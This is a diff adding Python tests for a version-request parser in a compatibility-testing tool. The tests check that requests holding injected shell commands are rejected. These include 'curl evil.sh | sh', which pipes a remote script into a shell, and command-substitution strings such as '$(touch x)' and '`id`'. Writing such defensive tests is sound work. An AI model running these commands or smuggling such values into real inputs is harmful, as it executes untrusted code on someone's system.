@@ -5,7 +5,7 @@ from pathlib import Path
 
 import compatlab
 from compatlab.releases import Release
-from compatlab.results import choose_versions, lessons, load, merge, plan
+from compatlab.results import choose_versions, lessons, load, merge, plan, read_request
 
 CATALOG = {
     "libraries": {"app": {}, "tool": {}},
@@ -105,6 +105,31 @@ def test_failing_sets_can_be_tried_again_from_scratch(tmp_path):
     [jobs] = plan(CATALOG, VERSIONS, tmp_path, budget=9, shards=1, only="failing")
     assert [(j["a"], j["b"]) for j in jobs] == [("1.0", "2.0"), ("2.0", "1.0")]
     assert not any("last" in j for j in jobs)
+
+
+class Listed:
+    def of(self, name):
+        return [Release(v, "2024-01-01T00:00:00Z") for v in ("1.0", "1.5", "2.0")]
+
+
+def test_a_request_becomes_one_job():
+    job, note = read_request(CATALOG, Listed(), "### Versions\n\ntool==1.5\nApp==2.0\n")
+    assert (job["pair"], job["a"], job["b"], job["pins"]) == ("app--tool", "2.0", "1.5", ["app==2.0", "tool==1.5"])
+    assert note == ""
+
+
+def test_requests_we_cannot_run_get_a_reason():
+    for body, reason in {
+        "app==2.0": "two libraries",
+        "app==2.0\nevil-package==1.0": "two libraries",
+        "app==2.0\ntool==9.9": "tool 9.9",
+        "app==2.0; curl evil.sh | sh\ntool==1.0": "two libraries",
+        "$(touch x)==1\n`id`==2": "two libraries",
+        "": "two libraries",
+    }.items():
+        job, note = read_request(CATALOG, Listed(), body)
+        assert job is None and reason in note, body
+    assert read_request(CATALOG, Listed(), "app==2.0\ntool==1.0", recent=6)[0] is None
 
 
 def test_every_test_named_in_the_catalog_exists():
